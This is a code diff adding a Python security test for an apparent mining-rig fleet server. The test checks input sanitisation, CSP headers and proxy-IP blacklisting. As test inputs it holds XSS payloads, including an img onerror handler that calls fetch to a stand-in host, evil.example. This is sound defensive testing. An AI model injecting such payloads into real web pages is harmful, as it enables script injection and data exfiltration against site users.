@@ -361,6 +361,74 @@ def test_session_revocation_and_access_controls():
         assert "admin(via=admin) 已下发 set_pool -> sec-rig-1" in log_txt, log_txt
 
 
+def test_xss_sanitization_csp_and_proxy_ip():
+    token = "adm_xss_test_token_9876"
+    with tempfile.TemporaryDirectory(prefix="bapi_xss_") as tmp:
+        proc, log_fp, _log_path, base = _start_server(
+            tmp,
+            {"admin_token": token, "blocked_register_ips": ["203.0.113.99"]},
+        )
+        try:
+            # 1) 拒绝含 HTML/JS 元字符的矿机名
+            st, _h, b_bad = _http(
+                base, "POST", "/api/report",
+                headers={"X-Rig-Token": "tok-bad-name"},
+                body={"name": "<img src=x onerror=alert(1)>", "token": "tok-bad-name",
+                      "client_version": "1.13.0.22", "wallet": "prl1testwallet000000000000000000000000"},
+            )
+            assert b_bad.get("ok") is False and "非法" in str(b_bad.get("error")), (st, b_bad)
+
+            # 2) gpus[0].index / model / hostname 注入 XSS 载荷 -> 服务端强类型清洗
+            xss_payload = '<img src=x onerror="fetch(\'https://evil.example\')">'
+            st, _h, rep = _http(
+                base, "POST", "/api/report",
+                headers={"X-Rig-Token": "tok-xss-1"},
+                body={
+                    "name": "xss-rig-1", "token": "tok-xss-1",
+                    "client_version": "1.13.0.22",
+                    "hostname": xss_payload,
+                    "wallet": "prl1testwallet000000000000000000000000",
+                    "gpus": [{"index": xss_payload, "model": f"RTX 4090 {xss_payload}",
+                              "temp": "nan", "fan": 50, "power": 200}],
+                    "miners": [{"type": "srbminer", "alive": True, "ths": "inf",
+                                "accepted": 1, "rejected": 0, "pool": "pool.pearlhash.xyz:9000"}],
+                },
+            )
+            assert st == 200 and rep.get("ok"), (st, rep)
+
+            st_fl, _h, fl = _http(base, "GET", "/api/fleet", headers={"X-Admin-Token": token})
+            assert st_fl == 200
+            rig = next(r for r in fl["rigs"] if r["name"] == "xss-rig-1")
+            g0 = rig["snapshot"]["gpus"][0]
+            assert isinstance(g0["index"], int) and g0["index"] == 0, g0
+            assert "<img" not in g0["model"] and "<img" not in rig["snapshot"]["hostname"], rig["snapshot"]
+            assert g0["temp"] == 0.0 and rig["snapshot"]["ths"] == 0.0, rig["snapshot"]
+
+            # 3) HTML 安全响应头与 CSP 阻断外发
+            st_html, hdrs, _b = _http(base, "GET", "/group")
+            assert st_html == 200, st_html
+            csp = hdrs.get("Content-Security-Policy") or ""
+            assert "connect-src 'self'" in csp and "img-src 'self'" in csp, hdrs
+            assert hdrs.get("X-Content-Type-Options") == "nosniff", hdrs
+            assert hdrs.get("X-Frame-Options") == "SAMEORIGIN", hdrs
+
+            # 4) 信任本机反代 X-Real-IP（黑名单 IP 通过本机反代仍被拦）
+            st_bl, _h, b_bl = _http(
+                base, "POST", "/api/report",
+                headers={"X-Rig-Token": "tok-xff-1", "X-Real-IP": "203.0.113.99"},
+                body={"name": "xff-rig-1", "token": "tok-xff-1",
+                      "client_version": "1.13.0.22",
+                      "wallet": "prl1testwallet000000000000000000000000"},
+            )
+            assert b_bl.get("ok") is False and "禁止注册" in str(b_bl.get("error")), (st_bl, b_bl)
+
+            # 5) 静态页面不再裸插 g.index
+            html_src = open(os.path.join(ROOT, "server", "static", "index.html"), encoding="utf-8").read()
+            assert "#${esc(g.index)}" in html_src and "#${g.index}" not in html_src
+        finally:
+            _stop_server(proc, log_fp)
+
+
 if __name__ == "__main__":
     test_security_hardening()
     print("[PASS] test_security_hardening")
@@ -370,4 +438,6 @@ if __name__ == "__main__":
     print("[PASS] test_antiflood_blacklist_and_rate_limit")
     test_session_revocation_and_access_controls()
     print("[PASS] test_session_revocation_and_access_controls")
+    test_xss_sanitization_csp_and_proxy_ip()
+    print("[PASS] test_xss_sanitization_csp_and_proxy_ip")
     print("ALL SECURITY TESTS PASSED")
